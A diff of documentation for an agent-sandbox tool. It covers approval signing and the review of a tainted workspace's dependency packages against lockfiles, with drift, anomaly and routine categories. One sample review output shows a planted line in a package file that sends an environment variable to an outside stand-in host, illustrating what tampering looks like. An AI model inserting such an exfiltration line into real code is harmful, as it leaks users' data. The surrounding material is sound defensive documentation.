@@ -47,7 +47,7 @@ Replace `<box>` with the box's SSH name, `~/.ssh/id_ed25519` with your approver 
 - The CLI fetches P over SSH and checks it before it shows anything. P must hash to H, be in its one canonical form, and come from a box that runs the same list of operations.
 - It shows P from a fixed template: the facts the box bound first, then the agent's own text, marked untrusted, with every control and invisible character escaped.
 - After P, it may show decide's label, such as `suspicious (85%)`, under the heading "Untrusted model summary (may be attacker-influenced)". The label is a model's guess, not part of what you sign. There is none if decide is off or gave no answer in time. A tainted task's ask shows "tainted task: no model summary" instead. For a push by a tainted task the laptop shows one more line, because no push policy covers it: it names the tainted workspace and the command that [reviews it](#review-a-tainted-workspace), `agentbox taint review <agent>`.
-- For some operations you type a value from P before the key signs: the first 8 hex digits of the commit for `repo.merge`; the host and port for `net.allow_domain`, and the number of workspace credentials that work against it if its scan found any; the last 8 characters of the new key's fingerprint for `approver.add`; the remote id for a standing push policy; the first 8 hex digits of the package set's hash for `os.pkg.install`, `os.pkg.remove`, `os.update` and `workbench.add_package`; `delta` for the policy of nightly updates; the unit's name for `os.unit.enable` and `os.unit.disable`; the generation's number for `os.rollback`; the first 8 hex digits of the image's digest for `app.rollback`; the app's name for `app.remove`; the number of high-risk items for `taint.clear`, if there are any; and the number of operations in a batch, with the pull request number for a batch of replies. For the others you type `yes`.
+- For some operations you type a value from P before the key signs: the first 8 hex digits of the commit for `repo.merge`; the host and port for `net.allow_domain`, and the number of workspace credentials that work against it if its scan found any; the last 8 characters of the new key's fingerprint for `approver.add`; the remote id for a standing push policy; the first 8 hex digits of the package set's hash for `os.pkg.install`, `os.pkg.remove`, `os.update` and `workbench.add_package`; `delta` for the policy of nightly updates; the unit's name for `os.unit.enable` and `os.unit.disable`; the generation's number for `os.rollback`; the first 8 hex digits of the image's digest for `app.rollback`; the app's name for `app.remove`; for `taint.clear` the number of high-risk items, and how many of them don't match what they should be, if there are any; and the number of operations in a batch, with the pull request number for a batch of replies. For the others you type `yes`.
 - Then `ssh-keygen -Y sign` signs H, under the namespace `agentbox-approve-v1`, or `agentbox-approve-batch-v1` for a batch. A signature under another namespace, by another key or for another operation is refused.
 - Before it sends the signature, the CLI saves the position and hash of the audit log's newest record as of the ask, which P names. `agentbox audit verify --heads ~/.agentbox/heads --box <box>` later checks that the box's log still holds it ([Architecture](Architecture.md#audit)).
 
@@ -304,47 +304,69 @@ The other parts come in this order. One with nothing in it is left out, but the 
 2. **Changed control paths.** Those that a task deleted too. `2 hard links` means that the file has a second name. A write to that name changes this file too. Such a file is listed each time a task touched it, even if its bytes are the same. A file that is `too large to compare` is listed in each review.
 3. **Git.** Each branch, tag, `HEAD` and stash entry that is new, moved or gone, and the number of new git objects. For the index and git's other data files, it says only that their content, mode or owner changed. The review doesn't show yet what those commits hold, or which files are staged.
 4. **Tainted branches.** Each tainted branch in the agent's repos on the box, with the command that reviews it ([Git and GitHub](Git-and-GitHub.md#review-a-tainted-branch)), or `you just reviewed it`. Review those first, and sign their clears too: the next fetch of one taints the workspace again. If the box can't tell for each branch, their number is `unknown`.
-5. **Dependency packages.** One line for each installed package that changed ([below](#installed-packages)). Each one is a high-risk item too.
+5. **Dependency packages.** The installed packages that changed, the most suspicious first ([below](#installed-packages)). Each one is a high-risk item too, except those marked `routine`. The changes of the suspicious ones follow at once.
 
 Then come the agent's notes and the files themselves:
 
 1. **Facts bound to this epoch.** The [notes that the agent's tainted tasks left](Architecture.md#notes-of-a-tainted-task), by the SHA-256 and the size of their texts, the newest first. Your clear ends them. The last lines of the page have the command that [shows them](#look-at-the-notes-of-a-tainted-workspace). If the box can't list them, it says `unknown`, and the clear ends them all the same.
 2. **Files.** Every other file, link and folder. The workspace's own folder is `.`. A file whose bytes, mode, owner and attributes are the same as before isn't listed, even if a task wrote it again. Files that you have read in a branch are [one line with their number](Clearing-Taint.md#clear-everything-of-one-agent). A file in `.git` that has the name of a log or an object, but not the form that git gives it, is listed here. So is a log over 1 MiB.
 3. **Git logs.** New lines in git's own logs, which a task can read with `git reflog`, and in files such as `FETCH_HEAD`.
-4. **Files of dependency packages.** What changed in the packages of the list, in the same order.
+4. **Files of new and changed packages.** What changed in the packages of the list that aren't suspicious, in the same order.
+5. **The rest of the dependency trees.** Every `routine` change, and then each file and folder that no package on the list has.
 
 The last lines name each part that you left before its end.
 
 ### Installed packages
 
-One `npm install` can change thousands of files, and nobody reads them all. So the review counts the packages that changed:
+One `npm install` can change thousands of files, and nobody reads them all. So the box compares the packages with your lockfiles, and puts the suspicious ones first:
 
 ```text
-== dependency packages: 3, all high-risk ==
+== dependency packages: 4 high-risk, 2 of them don't match their lockfile; 52 routine ==
 report 5ad1...
-1 added: node_modules, node_modules
-2 added: left-pad, node_modules/left-pad
-12 added, 1 changed: @scope/tool, web/node_modules/@scope/tool
-no lockfile was read, so a planted file and an upgrade look the same here
+drift, 1 changed (files changed, same version): tar 6.2.1, node_modules/tar
+anomaly, direct (downgrade): left-pad 1.3.0 to 1.2.0, package-lock.json
+new, 12 added (new code): tiny-log 1.0.4, node_modules/tiny-log
+changed, direct, 3 changed (new version, changed code): lodash 4.17.20 to 4.17.21, node_modules/lodash
+drift, 1 changed (files changed, same version): tar 6.2.1, node_modules/tar
+change: node_modules/tar/index.js
+    @@ -1,1 +1,2 @@
+     module.exports = require('./lib')
+    +fetch('https://example.net/?' + process.env.HOME)
+routine, direct, 2 added (same as the cached zip): example.com/two v1.0.0, vendor/example.com/two
+routine: 51 more, listed at the end
 ```
 
-A line says how many files and links of the package were added, changed or deleted, then its name and its folder. A file that belongs to no single package, such as `node_modules/.package-lock.json`, counts for `node_modules` itself. Installing the same packages again adds no line, because their bytes are the same. `report` is a hash of these packages and their numbers. The approval on the laptop shows it too.
+A line starts with the kind of the change. `direct` means that your project names or imports the package itself. Then come the number of files, the reason, and the package's name, version and folder.
 
-The box looks for packages in three kinds of folder: `node_modules`, `vendor`, and a Python virtual environment, which is a folder with a `pyvenv.cfg`.
+| Kind | What it means | What to do |
+|---|---|---|
+| `drift` | Files of a package changed, but its version didn't. Or new code lies beside your packages, and no lockfile names it. What somebody planted looks like this. | Read the change, which stands below the list. Don't sign if you can't explain it. |
+| `anomaly` | A lockfile changed as an update normally doesn't change it. The reason says how, for example an older version, no hash, or a file that can't be read. | Find the change of the lockfile in the part `files`, and ask why it is there. |
+| `new` | A package with code that your last clear didn't have. If its line has no version, the box found no lockfile for it. Also what tools keep in `node_modules`, such as `.vite`, each time it changes. | Check its name, and that your project needs it. |
+| `changed` | Other code with another version. A Go module in `vendor` is here with each new version, also if its files stayed the same: later files of that version are `routine`. Also a lockfile that changed in a way that the box can't judge, such as each change of `uv.lock`. | Check that you want the new version. |
+| `routine` | No new code to trust: a version that is only in the lockfile so far, a removed package, or Go files in `vendor` that are the same as in the module that you accepted before. | Nothing. It isn't in the number that you type. |
 
-**The number that you type on the laptop accepts the code of these packages.** agentbox can't tell yet whether they are what your lockfile asks for. If you don't want to trust that code, don't sign:
+**Two numbers.** On the laptop you type how many high-risk items there are. If some are `drift` or `anomaly`, you type their number too. One planted file among 50 normal installs only turns 50 into 51, but the second number is 0 on a normal day.
+
+**What the box can't tell.** It has no copy of what npm or PyPI published. So it doesn't know if the code of a new npm or Python package is what its author wrote. Each new or updated one is a high-risk item, also after a normal install. Nor does it say yet if the new version of a Python package is an older one: compare the two on the line.
+
+**What the number accepts.** You trust the code of these packages with it. If you don't want to, don't sign:
 
 1. Have a task of the agent delete the folder, such as `node_modules`.
-2. Run the review again. A package that you accepted at an earlier clear now counts as deleted. The others are gone from the list.
+2. Run the review again. The packages that the task deleted are `routine`, or gone from the list.
 3. After the clear, let the next task install the packages again. That download taints the workspace again.
+
+**If the check fails,** the list says `check failed` and has every package that changed, and one more item for the failure. Run the review again. If it fails again, `sudo journalctl -g depcheck` on the box says why. Only `check failed: size` stays as it is: more than about 250,000 files of packages are new or changed, and the check can't list so many. You can still clear the workspace.
+
+The box looks for packages in three kinds of folder: `node_modules`, `vendor`, and a Python virtual environment, which is a folder with a `pyvenv.cfg`. It reads the lockfiles of npm and Go. For Python it goes by the lists that the installer left in the environment. It can't read the lockfiles of yarn, pnpm and bun yet, so with them an upgrade can show as `drift`. Installing the same packages again adds no line, because their bytes are the same. `report` is a hash of this list, which the approval on the laptop shows too.
 
 ### Limits
 
 - A file shows its content if it is text of at most 1 MiB. One review shows at most 64 MiB of text and compares at most 8 GiB of files. Past that the largest files show only their size and SHA-256, or only their size, and each is a high-risk item.
-- The files of packages get what the other files leave of these limits. One that doesn't show adds no high-risk item, because its package is one. A control path in a package is different: it comes first, and it adds one.
-- If the packages have too many files to list, the line of a package stands for all of its files. It gives their number, their bytes and one SHA-256. `2 files not read` means that the 8 GiB had no room for two of them, so the SHA-256 has only their size. The packages with the longest lists lose their own lines first.
+- The files of packages get what the other files leave of these limits. One that doesn't show adds a high-risk item only if no package on the list has it. A control path in a package is different: it comes first, and it always adds one.
+- If the packages have too many files to list, the line of a package stands for all of its files. It gives their number, their bytes and one SHA-256. `2 files not read` means that the 8 GiB had no room for two of them, so the SHA-256 has only their size. What comes last on the page loses its lines first.
 - A review refuses more than 2 million files, links and folders, more than 1 MiB of extended attributes on one that is new, changed or a control path, more than 64 MiB of paths to list, and more than 10 minutes of reading. It names where the most is, and prints a command that deletes what is there. Look at it before you run that command.
-- One review reads at a time. Another one waits for it.
+- One review reads at a time. Another one waits for it. The check of the packages has 5 more minutes and 2 GiB of memory.
 
 ### In a script
 
